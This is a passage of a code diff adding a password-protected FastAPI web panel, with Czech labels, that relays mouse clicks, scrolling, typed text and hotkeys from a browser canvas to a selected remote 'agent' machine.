+      const nx = Math.max(0, Math.min(1, (e.clientX - rect.left) / rect.width));
+      const ny = Math.max(0, Math.min(1, (e.clientY - rect.top) / rect.height));
+      return { nx, ny };
+    }
+
+    const canvasEl = document.getElementById("remoteCanvas");
+    canvasEl.addEventListener("click", async (e) => {
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "click", nx: c.nx, ny: c.ny, button: "left" }, "Levé kliknutí");
+    });
+
+    canvasEl.addEventListener("contextmenu", async (e) => {
+      e.preventDefault();
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "click", nx: c.nx, ny: c.ny, button: "right" }, "Pravé kliknutí");
+    });
+
+    canvasEl.addEventListener("dblclick", async (e) => {
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "double_click", nx: c.nx, ny: c.ny }, "Dvojklik");
+    });
+
+    canvasEl.addEventListener("mousemove", async (e) => {
+      if (!currentAgent || !document.getElementById("followMouseChk").checked) return;
+      const now = Date.now();
+      if (now - lastMoveSent < 140) return;
+      lastMoveSent = now;
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      postScreenInput({ type: "move", nx: c.nx, ny: c.ny }, "");
+    });
+
+    async function sendScroll(dy) {
+      await postScreenInput({ type: "scroll", dy }, dy > 0 ? "Kolečko nahoru" : "Kolečko dolů");
+    }
+
+    async function sendText() {
+      const inp = document.getElementById("typeTextInput");
+      const txt = inp.value;
+      if (!txt) return;
+      await postScreenInput({ type: "text", text: txt }, "Text odeslán");
+      inp.value = "";
+    }
+
+    async function sendSpecialKey(key) {
+      await postScreenInput({ type: "key", key }, `Klávesa ${key}`);
+    }
+
+    async function sendHotkey(keys) {
+      await postScreenInput({ type: "hotkey", keys }, `Zkratka ${keys.join("+")}`);
+    }
+
+    refreshAgents();
+    setInterval(refreshAgents, 5000);
+    setInterval(pollFeed, 1000);
+  </script>
+</body>
+</html>
+"""
+
+
+@app.get("/", response_class=HTMLResponse)
+async def root_ui(_user: str = Depends(verify_auth)):
+    return HTML_PAGE
+
+
+if __name__ == "__main__":
+    uvicorn.run(app, host="0.0.0.0", port=PORT)
